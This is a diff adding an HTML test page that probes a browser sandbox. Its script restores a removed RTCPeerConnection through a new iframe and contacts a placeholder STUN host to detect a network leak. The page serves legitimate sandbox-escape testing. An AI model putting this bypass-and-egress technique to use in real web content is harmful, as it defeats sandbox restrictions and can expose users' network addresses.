@@ -1,0 +1,26 @@
+<html><head><meta name="shino-summary" content="攻め: WebRTC の STUN（試験）"><style>body{font:16px sans-serif;padding:12px}</style></head>
+<body><h3>rtc: STUN で外へ</h3><pre id="out"></pre>
+<script>
+const out = document.getElementById('out');
+const say = (k, v) => { out.textContent += k + ': ' + v + '\n'; };
+// The prelude takes RTCPeerConnection away; a frame of its own may bring it back.
+let PC = window.RTCPeerConnection;
+if (!PC) {
+  try {
+    const f = document.createElement('iframe');
+    document.body.appendChild(f);
+    PC = f.contentWindow.RTCPeerConnection;
+    say('from a frame', typeof PC);
+  } catch (e) { say('frame', 'threw ' + (e && e.name)); }
+}
+if (!PC) say('RTCPeerConnection', 'none');
+else {
+  try {
+    // The receiver's STUN port (UDP 3478 on the test machine): a packet there is a leak.
+    const pc = new PC({ iceServers: [{ urls: 'stun:__RECEIVER_HOST__:3478' }] });
+    pc.createDataChannel('x');
+    pc.onicecandidate = (e) => say('candidate', e.candidate ? e.candidate.candidate : 'end');
+    pc.createOffer().then((o) => pc.setLocalDescription(o)).catch((e) => say('offer', 'refused ' + e.name));
+  } catch (e) { say('new RTCPeerConnection', 'threw ' + (e && e.name)); }
+}
+</script></body></html>
